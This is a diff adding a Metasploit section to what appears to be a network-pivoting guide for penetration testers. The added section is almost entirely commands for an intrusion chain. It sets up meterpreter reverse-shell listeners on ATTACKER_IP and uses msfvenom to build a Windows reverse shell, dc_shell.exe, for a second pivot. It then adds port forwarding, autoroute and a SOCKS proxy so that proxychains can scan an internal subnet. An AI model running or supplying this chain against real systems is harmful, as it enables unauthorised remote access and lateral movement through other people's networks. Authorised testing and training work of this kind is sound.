@@ -41,3 +41,87 @@ Any connections on this ip:port will be relayed to the 11601 TCP local port of t
 
 A second session will appear on the server. Select it, and run the autoroute command. You can now access the final network.
 
+## Metasploit
+
+### 1) Set up Metasploit listener
+
+```
+use exploit/multi/handler
+set payload linux/x86/meterpreter/reverse_tcp
+set lhost ATTACKER_IP
+set lport 443
+exploit
+```
+### 2) On the first pivot machine, run a reverse shell to connect back to attacker machine
+
+```
+./revshell.elf
+```
+
+### 3) On Meterpreter session, set up a local port forwarding rule to forward all traffic destined to port 1234 on first pivot to port 8443 on attacker machine
+
+```
+portfwd add -R -l 8443 -p 1234 -L ATTACKER_IP
+```
+
+### 4) Create and upload a reverse shell on second pivot
+
+```
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=FIRST_PIVOT_IP -f exe -o dc_shell.exe LPORT=1234
+```
+
+Background the Meterpreter session
+
+```
+Background
+```
+
+### 5) Start another Metasploit listener
+
+```
+set payload windows/x64/meterpreter/reverse_tcp
+set lhost 0.0.0.0
+set lport 8443
+exploit
+```
+
+### 6) On the second pivot machine, run a reverse shell to connect
+
+```
+.\dc_shell.exe
+```
+
+### 7) On our second pivot Meterpreter session, set up a route to our desired subnet
+
+```
+run autoroute -s SUBNET/MASK
+```
+
+### 8) Check MSF routing table that it worked
+
+```
+background
+```
+```
+route print
+```
+
+### 9) Set up a SOCKS proxy
+
+```
+use auxiliary/server/socks_proxy
+show options
+set srvport 9050
+set version 4a
+run
+```
+
+### 10) Edit the /etc/proxychains.conf file to use port 9050 as specified above
+
+### 11) Run Nmap against our target to confirm that we are able to scan it
+
+```
+proxychains nmap -sT -p PORT TARGET_IP
+```
+
+### 12) Use whatever tools you like against the desired internal subnet via proxychains
